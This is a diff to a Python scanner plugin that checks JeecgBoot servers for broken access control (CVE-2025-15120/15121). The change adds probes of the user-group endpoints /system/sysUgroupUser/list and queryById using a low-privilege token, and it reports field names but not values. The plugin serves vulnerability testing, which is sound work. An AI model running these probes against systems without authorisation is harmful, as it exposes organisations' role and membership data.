@@ -28,10 +28,13 @@ TREE_PATHS = ("/sys/sysDepart/queryTreeList",)
 USER_PATH = "/sys/user/list"
 ROLE_PATH = "/sys/sysDepartRole/getDeptRoleList"
 BINDING_PATH = "/sys/sysDepartRole/getDeptRoleByUserId"
+UGROUP_LIST = "/system/sysUgroupUser/list"
+UGROUP_BY_ID = "/system/sysUgroupUser/queryById"
 PREFIXES = ("/jeecg-boot", "")
 DENIED_HINTS = ("没有权限", "未登录", "请登录", "unauthorized", "forbidden")
 ROLE_KEYS = ("roleName", "roleCode", "droleId", "departId", "roleId")
 BINDING_KEYS = ("userId", "droleId", "roleId", "departId")
+UGROUP_KEYS = ("userId", "groupId", "tenantId", "id")
 
 
 def _parse_json(text):
@@ -115,6 +118,18 @@ def _binding_rows(body):
     return [x for x in data if isinstance(x, dict) and any(k in x for k in BINDING_KEYS)]
 
 
+def _ugroup_rows(body):
+    data = _result(body)
+    if isinstance(data, dict):
+        for key in ("records", "list", "rows", "items"):
+            if isinstance(data.get(key), list):
+                data = data[key]
+                break
+    if not isinstance(data, list):
+        return []
+    return [x for x in data if isinstance(x, dict) and any(k in x for k in UGROUP_KEYS)]
+
+
 class JeecgDepartRoleAuthzPlugin(PluginBase):
     name = "JeecgBoot 部门角色列表越权"
     cve = "CVE-2025-15120"
@@ -128,7 +143,7 @@ class JeecgDepartRoleAuthzPlugin(PluginBase):
     vuln_type = "auth"
     description = (
         "JeecgBoot <=3.9.0 的 /sys/sysDepartRole/getDeptRoleList、getDeptRoleByUserId 缺少权限校验，"
-        "低权账号可读取任意部门的角色目录与用户角色绑定（CVE-2025-15120/15121）"
+        "低权账号可读取任意部门的角色目录、用户角色绑定与用户组成员关系（CVE-2025-15120/15121 与 sysUgroupUser 同族）"
     )
     fix = "升级 JeecgBoot 至 3.9.1+；为 sysDepartRole 只读接口补权限与部门归属校验"
     fix_detail = (
@@ -202,24 +217,7 @@ class JeecgDepartRoleAuthzPlugin(PluginBase):
         headers = {"X-Access-Token": token}
 
         # 2) 低权：先取部门/用户 id（只读），再读部门角色
-        depart_id = ""
-        for prefix in PREFIXES:
-            body = self._get_body(session, target, f"{prefix}{TREE_PATHS[0]}", {}, headers)
-            if body is not None:
-                depart_id = _first_id(body)
-                if depart_id:
-                    break
-        user_id = ""
-        for prefix in PREFIXES:
-            body = self._get_body(session, target, f"{prefix}{USER_PATH}", {"pageNo": "1", "pageSize": "1"}, headers)
-            if body is not None:
-                user_id = _first_id(body)
-                if user_id:
-                    break
-        if not depart_id:
-            depart_id = "1"
-        if not user_id:
-            user_id = "1"
+        depart_id, user_id = self._harvest_ids(session, target, headers)
 
         denied = 0
         saw_business = False
@@ -263,6 +261,16 @@ class JeecgDepartRoleAuthzPlugin(PluginBase):
                 emit(ok("存在 JeecgBoot 用户部门角色绑定越权（低权账号）"))
                 return hit
 
+        # 同族：用户组成员关系（/system/sysUgroupUser，公开 PoC JB-c081）
+        ug_hit, ug_denied, ug_business, ug_url = self._probe_ugroup(session, target, headers)
+        denied += ug_denied
+        saw_business = saw_business or ug_business
+        if ug_url:
+            last_url = ug_url
+        if ug_hit:
+            emit(ok("存在 JeecgBoot 用户组成员关系越权（低权账号）"))
+            return ug_hit
+
         if denied:
             emit(no("不存在 JeecgBoot 部门角色列表越权"))
             return ScanResult(
@@ -303,6 +311,115 @@ class JeecgDepartRoleAuthzPlugin(PluginBase):
         if resp is None or _is_denied(resp):
             return None
         return _body(resp)
+
+    def _harvest_ids(self, session, target: str, headers: dict):
+        """只读取部门 id 与用户 id；失败时回退到 1（仅公开 id，不遍历）。"""
+        depart_id = ""
+        for prefix in PREFIXES:
+            body = self._get_body(session, target, f"{prefix}{TREE_PATHS[0]}", {}, headers)
+            if body is not None:
+                depart_id = _first_id(body)
+                if depart_id:
+                    break
+        user_id = ""
+        for prefix in PREFIXES:
+            body = self._get_body(session, target, f"{prefix}{USER_PATH}", {"pageNo": "1", "pageSize": "1"}, headers)
+            if body is not None:
+                user_id = _first_id(body)
+                if user_id:
+                    break
+        return depart_id or "1", user_id or "1"
+
+    def _probe_ugroup(self, session, target: str, headers: dict):
+        """探测 /system/sysUgroupUser/list 与 queryById。
+
+        Returns:
+            (hit, denied_count, saw_business, last_url)
+        """
+        denied = 0
+        saw_business = False
+        last_url = ""
+        ugroup_id = ""
+        for prefix in PREFIXES:
+            url = join_url(target, f"{prefix}{UGROUP_LIST}")
+            resp = self._raw_get(session, target, f"{prefix}{UGROUP_LIST}", {"pageNo": "1", "pageSize": "5"}, headers)
+            if resp is None:
+                continue
+            last_url = url
+            if _is_denied(resp):
+                denied += 1
+                continue
+            body = _body(resp)
+            if body is None:
+                continue
+            saw_business = True
+            hit = self._ugroup_hit(url, body)
+            if hit:
+                return hit, denied, saw_business, last_url
+            ugroup_id = _first_id(body)
+        for prefix in PREFIXES:
+            url = join_url(target, f"{prefix}{UGROUP_BY_ID}")
+            target_id = ugroup_id or "1"
+            resp = self._raw_get(session, target, f"{prefix}{UGROUP_BY_ID}", {"id": target_id}, headers)
+            if resp is None:
+                continue
+            last_url = url
+            if _is_denied(resp):
+                denied += 1
+                continue
+            body = _body(resp)
+            if body is None:
+                continue
+            saw_business = True
+            hit = self._ugroup_by_id_hit(url, body)
+            if hit:
+                return hit, denied, saw_business, last_url
+        return None, denied, saw_business, last_url
+
+    def _ugroup_hit(self, url: str, body) -> ScanResult | None:
+        rows = _ugroup_rows(body)
+        if not rows:
+            return None
+        fields = sorted({key for row in rows for key in UGROUP_KEYS if row.get(key) not in (None, "", [], {})})
+        return ScanResult(
+            kind="vuln",
+            name=self.name,
+            severity=self.severity,
+            status=STATUS_CONFIRMED,
+            url=url,
+            evidence=f"低权账号读取用户组成员关系 {len(rows)} 条（ID 未输出），字段：{'、'.join(fields)}",
+            fix=self.fix,
+            extra={
+                "vuln_type": "auth",
+                "plugin_name": "jeecg_depart_role_authz",
+                "cve": self.cve,
+                "count": len(rows),
+                "fields": fields,
+            },
+        )
+
+    def _ugroup_by_id_hit(self, url: str, body) -> ScanResult | None:
+        data = _result(body)
+        if not isinstance(data, dict):
+            return None
+        fields = sorted(key for key in UGROUP_KEYS if data.get(key) not in (None, "", [], {}))
+        if not fields:
+            return None
+        return ScanResult(
+            kind="vuln",
+            name=self.name,
+            severity=self.severity,
+            status=STATUS_CONFIRMED,
+            url=url,
+            evidence=f"低权账号读取用户组成员记录，返回字段：{'、'.join(fields)}（值未输出）",
+            fix=self.fix,
+            extra={
+                "vuln_type": "auth",
+                "plugin_name": "jeecg_depart_role_authz",
+                "cve": self.cve,
+                "fields": fields,
+            },
+        )
 
     def _binding_hit(self, url: str, body) -> ScanResult | None:
         rows = _binding_rows(body)
